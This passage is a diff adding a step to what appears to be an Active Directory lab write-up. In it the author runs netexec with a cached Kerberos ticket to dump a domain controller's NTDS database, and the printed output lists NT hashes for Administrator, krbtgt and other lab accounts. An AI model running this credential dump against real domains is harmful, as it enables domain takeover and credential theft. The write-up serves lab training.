@@ -407,3 +407,22 @@ PolicyAppId                   :
 
 Now ill set the action to allow on the blocked ports, so i can dump NTDS
 
+```python
+❯❯❯ nxc smb dc01 --use-kcache --ntds                                                   
+SMB         dc01            445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:MILLENNIUM.CORP) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         dc01            445    DC01             [+] MILLENNIUM.CORP\athena from ccache (Pwn3d!)
+SMB         dc01            445    DC01             [+] Dumping the NTDS, this could take a while so go grab a redbull...
+SMB         dc01            445    DC01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:4366ec0f86e29be2a4a5e87a1ba922ec:::
+SMB         dc01            445    DC01             Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB         dc01            445    DC01             krbtgt:502:aad3b435b51404eeaad3b435b51404ee:5c72593d9552612093430f0b40d112bc:::
+SMB         dc01            445    DC01             MILLENNIUM.CORP\tester:1105:aad3b435b51404eeaad3b435b51404ee:879aa860ba74fd41c5c05addd70a1a77:::
+SMB         dc01            445    DC01             MILLENNIUM.CORP\ATHENA:1106:aad3b435b51404eeaad3b435b51404ee:ab3771ce4ec53c16e4feae2b331cb9fe:::
+SMB         dc01            445    DC01             MILLENNIUM.CORP\Sully:1107:aad3b435b51404eeaad3b435b51404ee:7824282ac1df535de6726dac2b68556e:::
+SMB         dc01            445    DC01             DC01$:1000:aad3b435b51404eeaad3b435b51404ee:2608b492dbdf2163d00a7804c8aed4b7:::
+SMB         dc01            445    DC01             [+] Dumped 7 NTDS hashes to /home/kali/.nxc/logs/ntds/DC01_dc01_2026-12-08_201830.ntds of which 6 were added to the database
+SMB         dc01            445    DC01             [*] To extract only enabled accounts from the output file, run the following command: 
+SMB         dc01            445    DC01             [*] grep -iv disabled /home/kali/.nxc/logs/ntds/DC01_dc01_2026-12-08_201830.ntds | cut -d ':' -f1
+```
+
+Now i can use the `krbtgt` NT hash to complete the lab, this lab was not after flags it wanted the NT hash of the `krbtgt` account
+
